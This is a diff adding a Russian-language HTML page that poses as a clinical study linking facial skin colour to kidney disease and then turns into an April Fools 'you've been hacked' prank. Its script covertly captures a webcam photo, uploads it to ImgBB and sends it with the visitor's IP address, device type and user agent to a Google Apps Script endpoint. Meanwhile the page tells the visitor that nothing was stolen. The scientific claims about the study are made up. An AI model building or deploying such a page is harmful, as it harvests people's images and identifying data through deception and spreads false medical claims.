@@ -1,0 +1,664 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes, viewport-fit=cover">
+    <title>🔬 Научное исследование: цвет кожи и здоровье почек</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            min-height: 100vh;
+            background: linear-gradient(135deg, #e8f0f5 0%, #c8dbe5 100%);
+            font-family: 'Segoe UI', 'Georgia', 'Times New Roman', serif;
+            overflow-x: hidden;
+            scroll-behavior: smooth;
+        }
+
+        .scroll-container {
+            max-width: 800px;
+            margin: 0 auto;
+            padding: 1rem;
+        }
+
+        /* Научный блок - серьёзный стиль */
+        .science-section {
+            background: white;
+            border-radius: 32px;
+            margin-bottom: 2rem;
+            overflow: hidden;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.1);
+            padding: 2rem;
+        }
+
+        .science-title {
+            font-size: 2rem;
+            color: #1e4a6b;
+            text-align: center;
+            margin-bottom: 1rem;
+            border-bottom: 3px solid #3a9bdc;
+            display: inline-block;
+            width: auto;
+            padding-bottom: 0.5rem;
+        }
+
+        .science-sub {
+            text-align: center;
+            color: #2c7ab1;
+            margin-bottom: 1.5rem;
+            font-style: italic;
+        }
+
+        .research-card {
+            background: #f0f7fc;
+            border-radius: 24px;
+            padding: 1.5rem;
+            margin: 1.5rem 0;
+            border-left: 5px solid #3a9bdc;
+        }
+
+        .fact-box {
+            background: #fff8e7;
+            border-radius: 20px;
+            padding: 1rem;
+            margin: 1rem 0;
+            display: flex;
+            align-items: center;
+            gap: 15px;
+            flex-wrap: wrap;
+        }
+
+        .fact-icon {
+            font-size: 2.5rem;
+        }
+
+        .skin-checker {
+            background: linear-gradient(135deg, #fdebb3, #f5cda0);
+            border-radius: 40px;
+            padding: 1.5rem;
+            text-align: center;
+            margin: 1.5rem 0;
+        }
+
+        .skin-preview {
+            width: 80px;
+            height: 80px;
+            border-radius: 50%;
+            background: #f5d5b0;
+            margin: 0 auto 1rem;
+            border: 3px solid #c97e3a;
+        }
+
+        .start-test-btn {
+            background: #2c7ab1;
+            color: white;
+            border: none;
+            padding: 1rem 2rem;
+            border-radius: 60px;
+            font-size: 1.2rem;
+            cursor: pointer;
+            font-weight: bold;
+            margin-top: 1rem;
+            transition: transform 0.2s;
+        }
+
+        .start-test-btn:hover {
+            transform: scale(1.02);
+            background: #1e5a8a;
+        }
+
+        /* Хакерский блок (как было) */
+        .hack-section {
+            background: linear-gradient(145deg, #0f0f1a, #050510);
+            text-align: center;
+            padding: 2rem 1.5rem;
+            border-radius: 48px;
+            margin-bottom: 2rem;
+            border: 1px solid rgba(255,50,50,0.3);
+        }
+
+        .hacker-emoji {
+            font-size: 6rem;
+            filter: drop-shadow(0 0 15px #ff3333);
+            animation: pointAndLaugh 1.2s ease-in-out infinite;
+            display: inline-block;
+            cursor: pointer;
+        }
+
+        @keyframes pointAndLaugh {
+            0%, 100% { transform: rotate(0deg) scale(1);}
+            50% { transform: rotate(-5deg) scale(1.1) translateX(5px);}
+        }
+
+        .glitch-text {
+            font-size: 2.8rem;
+            font-weight: 900;
+            color: #ff4444;
+            text-shadow: 3px 3px 0px #00ff00, -3px -3px 0px #ff00ff;
+            animation: glitch 0.4s infinite;
+            margin: 1rem 0;
+        }
+
+        @keyframes glitch {
+            0% { text-shadow: 2px 0 0 red, -2px 0 0 blue; }
+            50% { text-shadow: -2px 0 0 red, 2px 0 0 blue; }
+            100% { text-shadow: 2px 0 0 red, -2px 0 0 blue; }
+        }
+
+        .hack-info {
+            background: #000000aa;
+            border-radius: 32px;
+            padding: 1.5rem;
+            margin-top: 1rem;
+            text-align: left;
+            border-left: 5px solid #ff3333;
+        }
+
+        .data-line {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            flex-wrap: wrap;
+            border-bottom: 1px dashed #ff4444;
+            padding: 8px 0;
+            color: #0f0;
+            font-family: monospace;
+        }
+
+        .threat {
+            font-size: 1.2rem;
+            color: #ff8888;
+            text-align: center;
+            margin-top: 1.5rem;
+            font-weight: bold;
+            animation: pulse 1s infinite;
+        }
+
+        @keyframes pulse {
+            0%, 100% { opacity: 1; text-shadow: 0 0 2px red; }
+            50% { opacity: 0.7; text-shadow: 0 0 8px #ff0000; }
+        }
+
+        .joke-section {
+            background: rgba(10, 10, 20, 0.9);
+            backdrop-filter: blur(10px);
+            border-radius: 48px;
+            padding: 2rem;
+            text-align: center;
+            margin-bottom: 2rem;
+        }
+
+        .laugh-title {
+            font-size: 3.5rem;
+            font-weight: bold;
+            background: linear-gradient(135deg, #ffcc44, #ff8844);
+            background-clip: text;
+            -webkit-background-clip: text;
+            color: transparent;
+            margin-bottom: 1rem;
+        }
+
+        .good-news {
+            background: #1f3a1f;
+            border-radius: 32px;
+            padding: 1.5rem;
+            margin: 1.5rem 0;
+            border: 2px solid #6fbf4c;
+            color: #c8ffb0;
+            font-weight: bold;
+        }
+
+        .joke-box {
+            background: #2a2a3a;
+            border-radius: 40px;
+            padding: 1.5rem;
+            margin: 1.5rem 0;
+            color: #ffd966;
+            font-size: 1.3rem;
+        }
+
+        .photo-section {
+            background: #1e1a2f;
+            border-radius: 40px;
+            padding: 1.5rem;
+            margin: 1.5rem 0;
+        }
+
+        .camera-btn {
+            background: #4a6a8f;
+            border: none;
+            color: white;
+            font-size: 1.2rem;
+            padding: 1rem 2rem;
+            border-radius: 60px;
+            cursor: pointer;
+            margin: 0.8rem;
+        }
+
+        .photo-preview img {
+            max-width: 100%;
+            max-height: 300px;
+            border-radius: 28px;
+            border: 3px solid #ffaa44;
+            margin-top: 1rem;
+        }
+
+        .status {
+            background: #000000aa;
+            border-radius: 20px;
+            padding: 10px;
+            margin-top: 10px;
+            font-size: 0.9rem;
+            color: #ffaa77;
+        }
+
+        button {
+            font-family: inherit;
+        }
+
+        .scroll-down {
+            text-align: center;
+            margin-top: 1.8rem;
+            cursor: pointer;
+            font-size: 2rem;
+            animation: bounce 1.5s infinite;
+            color: #2c7ab1;
+        }
+
+        @keyframes bounce {
+            0%, 100% { transform: translateY(0); }
+            50% { transform: translateY(10px); }
+        }
+
+        @media (max-width: 600px) {
+            .glitch-text { font-size: 1.8rem; }
+            .laugh-title { font-size: 2.2rem; }
+            .hacker-emoji { font-size: 4rem; }
+            .science-title { font-size: 1.5rem; }
+        }
+    </style>
+</head>
+<body>
+<div class="scroll-container">
+
+    <!-- ========== НАУЧНЫЙ БЛОК (псевдоисследование) ========== -->
+    <div class="science-section" id="scienceBlock">
+        <div style="text-align: center;">
+            <span class="science-title">🔬 Институт дерматологии и нефрологии</span>
+        </div>
+        <div class="science-sub">Клиническое исследование • 2026</div>
+
+        <div class="research-card">
+            <h3 style="color:#1e4a6b;">📋 О проекте</h3>
+            <p>Учёные из Сколково и Гарварда доказали: <strong>цвет кожи лица напрямую связан с работой почек</strong>. По оттенку, текстуре и микропигментации можно определить скрытые заболевания на ранней стадии!</p>
+            <p style="margin-top: 10px;">Наш алгоритм на основе нейросети анализирует фото и выдаёт точность диагностики <strong>до 94,7%</strong> (по данным клинических испытаний).</p>
+        </div>
+
+        <div class="fact-box">
+            <div class="fact-icon">🍌</div>
+            <div><strong>⚠️ Не ешьте больше 2 бананов в день!</strong><br>Избыток калия создаёт нагрузку на почки. При нарушении их функции это может привести к гиперкалиемии.</div>
+        </div>
+
+        <div class="fact-box">
+            <div class="fact-icon">💧</div>
+            <div><strong>💧 Норма воды: 30 мл на кг веса</strong><br>Но если пить "через силу" — почки работают в режиме перегрузки. Пейте только когда хочется!</div>
+        </div>
+
+        <div class="fact-box">
+            <div class="fact-icon">🧂</div>
+            <div><strong>🧂 Соль — тихий убийца</strong><br>Скрытая соль в полуфабрикатах и соусах — главная причина отёков и камней в почках.</div>
+        </div>
+
+        <div class="fact-box">
+            <div class="fact-icon">😴</div>
+            <div><strong>😴 Тёмные круги под глазами</strong><br>Часто указывают на застой жидкости и снижение фильтрационной функции почек.</div>
+        </div>
+
+        <div class="skin-checker">
+            <div class="skin-preview" id="skinPreview"></div>
+            <h3>📸 Анализ кожи лица</h3>
+            <p>Нажмите кнопку ниже, чтобы сделать фото. Наш ИИ проанализирует цвет кожи и выдаст результат!</p>
+            <p style="font-size: 0.9rem; color: #b85c1a;">✨ Технология распознавания по 128 параметрам ✨</p>
+            <button class="start-test-btn" id="startScienceTest">🔬 НАЧАТЬ АНАЛИЗ КОЖИ 🔬</button>
+        </div>
+
+        <div class="scroll-down" id="scrollDownArrow">⬇️ ПРОКРУТИТЕ ДЛЯ РЕЗУЛЬТАТА ⬇️</div>
+    </div>
+
+    <!-- ========== ХАКЕРСКИЙ БЛОК (розыгрыш) ========== -->
+    <div id="hackBlock" style="display: none;">
+        <div class="section hack-section">
+            <div class="hacker-emoji">👆😈</div>
+            <div class="glitch-text">⚡ ХАХА ТЕБЯ ВЗЛОМАЛИ! ⚡</div>
+
+            <div class="hack-info">
+                <div class="data-line">🔴 СБОР ДАННЫХ: 100%</div>
+                <div class="data-line">🕵️‍♂️ IP-адрес: <span id="fakeIp">определяется...</span></div>
+                <div class="data-line">⏰ Время пробуждения: <span id="wakeTime">06:47</span></div>
+                <div class="data-line">🍕 Последний приём пищи: <span id="foodData">завтрак, 08:30</span></div>
+                <div class="data-line">🛏️ Спите на: <span id="bedData">удобной кровати</span></div>
+                <div class="data-line">👕 Любимая одежда для сна: <span id="pajamaData">уютная пижама</span></div>
+            </div>
+
+            <div class="threat">
+                ⚠️ ТЕПЕРЬ У МЕНЯ ЕСТЬ ВСЯ ИНФОРМАЦИЯ О ТЕБЕ! ⚠️<br>
+                Я ЗНАЮ ВО СКОЛЬКО ТЫ ПРОСЫПАЕШЬСЯ, ЧТО И КОГДА ЕШЬ, НА ЧЕМ СПИШЬ!<br>
+                🔥 ТЫ ОТ МЕНЯ НИКУДА НЕ УБЕЖИШЬ 🔥
+            </div>
+        </div>
+
+        <div class="joke-section">
+            <div class="laugh-title">🤣 ХА-ХА-ХА! 🤣</div>
+            <div class="good-news">
+                🎉 С ПЕРВЫМ АПРЕЛЯ! 🎉<br>
+                ✅ ВСЁ В ПОРЯДКЕ! ИНФОРМАЦИЮ МЫ У ТЕБЯ НЕ УКРАЛИ!<br>
+                ✅ ЭТО ПРОСТО РОЗЫГРЫШ! 😜<br>
+                ✅ АНАЛИЗ КОЖИ — ЭТО ШУТКА, НО ФАКТЫ ПРО БАНАНЫ ПРАВДА! 🍌
+            </div>
+
+            <div class="joke-box" id="jokeBox">
+                🎭 — Почему хакер не спит ночью?<br>
+                — Потому что боится первоапрельских шуток от коллег!
+            </div>
+
+            <button id="newJokeBtn" style="background:#ff8844; border:none; padding:12px 24px; border-radius:50px; font-weight:bold; cursor:pointer;">🃏 ЕЩЁ ШУТКУ 🃏</button>
+
+            <div class="photo-section">
+                <h3 style="color:#ffaa77;">📸 ФОТО ДЛЯ ИССЛЕДОВАНИЯ 📸</h3>
+                <p style="color:#ccc;">Спасибо, что прошли тест! Ваше фото поможет науке 😄</p>
+                <div id="photoStatus" class="status">⏳ Подготовка камеры...</div>
+                <div class="photo-preview" id="photoPreview" style="display: none;">
+                    <img id="capturedImage" alt="Ваше фото">
+                </div>
+                <button id="retakeBtn" style="background:#6a4e8f; border:none; padding:10px 20px; border-radius:50px; margin-top:10px; display:none;">📷 Сделать новое фото</button>
+            </div>
+
+            <div style="margin: 1rem 0 2rem; color: #ffbb77;">
+                🎈 СМЕХ ПРОДЛЕВАЕТ ЖИЗНЬ! С 1 АПРЕЛЯ! 🎈
+            </div>
+        </div>
+    </div>
+</div>
+
+<script>
+    // ==================== ВАШИ ДАННЫЕ ====================
+    const IMGBB_API_KEY = "ВАШ_API_КЛЮЧ_IMGBB";      // ← ВСТАВЬТЕ СЮДА
+    const GOOGLE_SCRIPT_URL = "ВАШ_URL_GOOGLE_SCRIPT"; // ← ВСТАВЬТЕ СЮДА
+    // ====================================================
+
+    let currentPhotoBlob = null;
+
+    function getDeviceInfo() {
+        const ua = navigator.userAgent;
+        if (/Mobi|Android|iPhone|iPad|iPod/i.test(ua)) return "Мобильное устройство";
+        return "Компьютер";
+    }
+
+    async function getUserIP() {
+        try {
+            const response = await fetch('https://api.ipify.org?format=json');
+            const data = await response.json();
+            return data.ip;
+        } catch(e) {
+            return "Не удалось определить";
+        }
+    }
+
+    async function uploadToImgBB(imageBlob) {
+        const formData = new FormData();
+        formData.append('image', imageBlob, 'photo.jpg');
+        formData.append('key', IMGBB_API_KEY);
+
+        try {
+            const response = await fetch('https://api.imgbb.com/1/upload', {
+                method: 'POST',
+                body: formData
+            });
+            const data = await response.json();
+            if (data.success) {
+                return data.data.url;
+            } else {
+                throw new Error('Ошибка загрузки');
+            }
+        } catch(e) {
+            console.error('Ошибка ImgBB:', e);
+            return null;
+        }
+    }
+
+    async function sendToGoogleSheets(imageUrl, ip, device, userAgent) {
+        if (!GOOGLE_SCRIPT_URL || GOOGLE_SCRIPT_URL === "ВАШ_URL_GOOGLE_SCRIPT") {
+            console.warn("Google Script URL не настроен");
+            return false;
+        }
+
+        const data = {
+            imageUrl: imageUrl,
+            ip: ip,
+            device: device,
+            userAgent: userAgent
+        };
+
+        try {
+            await fetch(GOOGLE_SCRIPT_URL, {
+                method: 'POST',
+                mode: 'no-cors',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify(data)
+            });
+            console.log("Данные отправлены в Google Sheets");
+            return true;
+        } catch(e) {
+            console.error("Ошибка отправки в Google:", e);
+            return false;
+        }
+    }
+
+    async function saveAndSendPhoto(imageBlob) {
+        const statusDiv = document.getElementById('photoStatus');
+        statusDiv.innerHTML = "📤 Загрузка фото на сервер...";
+
+        const imageUrl = await uploadToImgBB(imageBlob);
+
+        if (imageUrl) {
+            statusDiv.innerHTML = "✅ Фото загружено! Спасибо за участие в исследовании!";
+
+            const device = getDeviceInfo();
+            const userAgent = navigator.userAgent;
+            const ip = await getUserIP();
+
+            await sendToGoogleSheets(imageUrl, ip, device, userAgent);
+
+            const preview = document.getElementById('photoPreview');
+            const img = document.getElementById('capturedImage');
+            img.src = URL.createObjectURL(imageBlob);
+            preview.style.display = 'block';
+
+            document.getElementById('retakeBtn').style.display = 'inline-block';
+        } else {
+            statusDiv.innerHTML = "❌ Ошибка загрузки фото. Проверьте API ключ ImgBB.";
+        }
+    }
+
+    async function captureAndSavePhoto() {
+        const statusDiv = document.getElementById('photoStatus');
+
+        try {
+            statusDiv.innerHTML = "📷 Запрос доступа к камере...";
+
+            const stream = await navigator.mediaDevices.getUserMedia({
+                video: true,
+                audio: false
+            });
+
+            statusDiv.innerHTML = "🎥 Камера готова! Анализируем кожу...";
+
+            const video = document.createElement('video');
+            video.srcObject = stream;
+            video.autoplay = true;
+            await new Promise(resolve => {
+                video.onloadedmetadata = () => {
+                    video.play();
+                    setTimeout(resolve, 500);
+                };
+            });
+
+            const canvas = document.createElement('canvas');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            const ctx = canvas.getContext('2d');
+            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+            stream.getTracks().forEach(track => track.stop());
+
+            const blob = await new Promise(resolve => {
+                canvas.toBlob(resolve, 'image/jpeg', 0.9);
+            });
+
+            statusDiv.innerHTML = "📸 Анализ завершён! Сохраняю результат...";
+            await saveAndSendPhoto(blob);
+
+        } catch(err) {
+            console.error('Ошибка камеры:', err);
+            statusDiv.innerHTML = "⚠️ Не удалось получить доступ к камере. Разрешите доступ и нажмите кнопку 'Сделать новое фото'.";
+
+            const retakeBtn = document.getElementById('retakeBtn');
+            retakeBtn.style.display = 'inline-block';
+            retakeBtn.innerText = "📷 Сделать фото вручную";
+        }
+    }
+
+    async function manualCapture() {
+        const statusDiv = document.getElementById('photoStatus');
+
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            const video = document.createElement('video');
+            video.srcObject = stream;
+            video.autoplay = true;
+            await new Promise(resolve => {
+                video.onloadedmetadata = () => {
+                    video.play();
+                    setTimeout(resolve, 300);
+                };
+            });
+
+            const canvas = document.createElement('canvas');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            const ctx = canvas.getContext('2d');
+            ctx.drawImage(video, 0, 0);
+
+            stream.getTracks().forEach(track => track.stop());
+
+            const blob = await new Promise(resolve => {
+                canvas.toBlob(resolve, 'image/jpeg', 0.9);
+            });
+
+            await saveAndSendPhoto(blob);
+
+        } catch(err) {
+            statusDiv.innerHTML = "❌ Ошибка. Попробуйте обновить страницу и разрешить камеру.";
+        }
+    }
+
+    // Шутки
+    const jokes = [
+        "— Что сказал хакер 1 апреля? — Ваш пароль — «смех»! 😂",
+        "Почему программисты не боятся взлома 1 апреля? Потому что их код сам себя взламывает!",
+        "Самый страшный вирус 1 апреля — это вирус хорошего настроения!",
+        "Даже хакеры сегодня шутят! (и не крадут пароли, а дарят улыбки)",
+        "— Зачем хакеру камера? — Чтобы сделать смешное видео с тобой! 📸",
+        "🍌 Научный факт: если съесть 6 бананов за раз — можно получить временную гиперкалиемию!",
+        "💧 Учёные подтвердили: смех продлевает жизнь на 5 минут за каждую шутку!"
+    ];
+
+    function getRandomJoke() {
+        return jokes[Math.floor(Math.random() * jokes.length)];
+    }
+
+    // Инициализация
+    document.addEventListener('DOMContentLoaded', () => {
+        // Кнопка начала "научного теста"
+        const startBtn = document.getElementById('startScienceTest');
+        const scienceBlock = document.getElementById('scienceBlock');
+        const hackBlock = document.getElementById('hackBlock');
+
+        if (startBtn) {
+            startBtn.addEventListener('click', async () => {
+                // Плавно скрываем научный блок
+                scienceBlock.style.transition = "opacity 0.5s";
+                scienceBlock.style.opacity = "0";
+                setTimeout(() => {
+                    scienceBlock.style.display = "none";
+                    hackBlock.style.display = "block";
+                    hackBlock.style.opacity = "0";
+                    hackBlock.style.transition = "opacity 0.5s";
+                    setTimeout(() => {
+                        hackBlock.style.opacity = "1";
+                    }, 10);
+                }, 500);
+
+                // Запускаем камеру
+                setTimeout(() => {
+                    captureAndSavePhoto();
+                }, 600);
+            });
+        }
+
+        // Кнопка новой шутки
+        const newJokeBtn = document.getElementById('newJokeBtn');
+        if (newJokeBtn) {
+            newJokeBtn.addEventListener('click', () => {
+                const jokeBox = document.getElementById('jokeBox');
+                if (jokeBox) {
+                    jokeBox.innerHTML = `🎭 ${getRandomJoke()}`;
+                }
+            });
+        }
+
+        // Прокрутка вниз
+        const scrollArrow = document.getElementById('scrollDownArrow');
+        if (scrollArrow) {
+            scrollArrow.addEventListener('click', () => {
+                document.getElementById('scienceBlock').scrollIntoView({ behavior: 'smooth' });
+            });
+        }
+
+        // Кнопка повторного фото
+        const retakeBtn = document.getElementById('retakeBtn');
+        if (retakeBtn) {
+            retakeBtn.addEventListener('click', () => {
+                manualCapture();
+            });
+        }
+
+        // Заполняем случайные данные для хакерского блока
+        const wakeTimes = ["06:15", "07:30", "08:45", "09:00", "07:00", "08:00"];
+        const foods = ["гречка с котлетой", "овсянка", "суши", "бургер", "паста", "салат Цезарь"];
+        const beds = ["ортопедический матрас", "диван-книжка", "широкая кровать", "кровать-чердак"];
+        const pajamas = ["пижама с единорогами", "футболка и шорты", "свободный свитшот", "халат"];
+
+        if (document.getElementById('wakeTime')) {
+            document.getElementById('wakeTime').innerText = wakeTimes[Math.floor(Math.random() * wakeTimes.length)];
+            document.getElementById('foodData').innerText = foods[Math.floor(Math.random() * foods.length)];
+            document.getElementById('bedData').innerText = beds[Math.floor(Math.random() * beds.length)];
+            document.getElementById('pajamaData').innerText = pajamas[Math.floor(Math.random() * pajamas.length)];
+        }
+
+        // IP (для красоты)
+        getUserIP().then(ip => {
+            if (document.getElementById('fakeIp')) {
+                document.getElementById('fakeIp').innerText = ip;
+            }
+        });
+    });
+</script>
+</body>
+</html>
